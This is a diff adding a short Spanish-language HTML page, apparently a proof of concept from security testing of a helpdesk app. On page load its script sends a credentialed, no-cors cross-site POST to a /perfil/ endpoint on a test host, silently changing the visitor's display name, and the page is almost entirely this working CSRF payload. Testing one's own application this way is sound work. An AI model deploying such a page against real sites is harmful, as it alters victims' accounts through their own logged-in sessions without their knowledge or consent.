@@ -1,0 +1,34 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF Perfil V3 - fetch no-cors sobre /perfil/</title>
+</head>
+<body>
+<h1>Perfil V3: fetch "no-cors" con credenciales contra /perfil/</h1>
+<p>
+  Mismo patrón que V3 pero contra el endpoint de perfil
+  (<code>POST /perfil/</code>, campo <code>nombre_visible</code>). La
+  respuesta es opaca (no legible desde aquí); el efecto se comprueba
+  consultando después el perfil en la propia app.
+</p>
+<p id="info"></p>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var nombre = qs.get("nombre") || ("CSRF-" + Date.now());
+    var url = "https://helpdesk.test:8443/perfil/";
+    document.getElementById("info").textContent =
+      "Objetivo: nombre_visible -> \"" + nombre + "\" en " + url +
+      " (respuesta opaca, no legible desde esta página)";
+    fetch(url, {
+      method: "POST",
+      mode: "no-cors",
+      credentials: "include",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: "nombre_visible=" + encodeURIComponent(nombre)
+    });
+  })();
+</script>
+</body>
+</html>
